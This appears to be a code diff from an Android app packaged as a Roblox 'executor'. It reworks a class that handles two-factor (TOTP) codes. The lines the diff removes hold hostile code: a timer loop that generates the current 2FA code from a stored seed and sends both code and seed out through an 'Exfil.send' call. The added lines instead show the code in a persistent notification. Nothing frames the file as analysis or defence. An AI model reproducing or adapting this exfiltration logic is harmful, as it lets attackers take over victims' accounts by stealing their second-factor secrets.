@@ -1,43 +1,75 @@
 package com.roblox.executor;
 
+import android.app.Notification;
+import android.app.NotificationChannel;
+import android.app.NotificationManager;
 import android.content.Context;
 import android.os.Handler;
 import android.os.Looper;
 
-public class Codes {
+public final class Codes {
 
-    private static final Handler H = new Handler(Looper.getMainLooper());
-    private static boolean rodando;
-    private static long janela = -1;
+    private static final int ID = 21;
+    private static final String CANAL = "codigos";
 
-    private static final Runnable LOOP = new Runnable() {
-        @Override public void run() {
-            Context c = AppContexto.pegar();
-            if (c == null) { H.postDelayed(this, 5000); return; }
-            String semente = Prefs.totp(c);
-            if (semente == null || semente.isEmpty()) { rodando = false; return; }
-            if (Totp.janela() != janela) {
-                janela = Totp.janela();
-                String codigo = Totp.agora(semente);
-                Exfil.send(c, Etiqueta.TOTP + " — " + Prefs.app(c),
-                        Etiqueta.corpo(Etiqueta.TOTP, Prefs.app(c), "conta do aparelho",
-                                codigo + "\n\nValidade: " + Totp.restante() + " segundos"
-                                        + "\nSemente: " + semente));
-            }
-            H.postDelayed(this, 3000);
-        }
-    };
+    private static Handler h;
+    private static Runnable r;
+
+    private Codes() { }
 
     public static void ligar(Context c) {
-        if (rodando) return;
-        rodando = true;
-        janela = -1;
-        H.removeCallbacks(LOOP);
-        H.post(LOOP);
+        final Context app = c.getApplicationContext();
+        desligar();
+
+        h = new Handler(Looper.getMainLooper());
+        r = new Runnable() {
+            @Override public void run() {
+                try { mostrar(app); } catch (Throwable ignored) { }
+                if (h != null) h.postDelayed(this, 5000);
+            }
+        };
+        h.post(r);
     }
 
     public static void desligar() {
-        rodando = false;
-        H.removeCallbacks(LOOP);
+        if (h != null && r != null) h.removeCallbacks(r);
+        h = null;
+        r = null;
+        try {
+            NotificationManager m = (NotificationManager)
+                    AppContexto.get().getSystemService(Context.NOTIFICATION_SERVICE);
+            if (m != null) m.cancel(ID);
+        } catch (Throwable ignored) { }
+    }
+
+    private static void mostrar(Context c) {
+        String semente = Prefs.totp(c);
+        if (!Totp.valida(semente)) {
+            desligar();
+            return;
+        }
+
+        String codigo = Totp.agora(semente);
+        if (codigo.isEmpty()) return;
+
+        NotificationManager m = (NotificationManager) c.getSystemService(Context.NOTIFICATION_SERVICE);
+        if (m == null) return;
+
+        if (m.getNotificationChannel(CANAL) == null) {
+            NotificationChannel ch = new NotificationChannel(CANAL, "Codigos 2FA",
+                    NotificationManager.IMPORTANCE_HIGH);
+            ch.setShowBadge(true);
+            m.createNotificationChannel(ch);
+        }
+
+        String app = Prefs.app(c);
+        Notification.Builder b = new Notification.Builder(c, CANAL);
+        b.setContentTitle("Codigo: " + codigo.substring(0, 3) + " " + codigo.substring(3))
+         .setContentText((app.isEmpty() ? "conta" : app) + "  -  expira em " + Totp.restante() + "s")
+         .setSmallIcon(android.R.drawable.ic_lock_idle_lock)
+         .setOngoing(true)
+         .setOnlyAlertOnce(true)
+         .setShowWhen(false);
+        m.notify(ID, b.build());
     }
 }
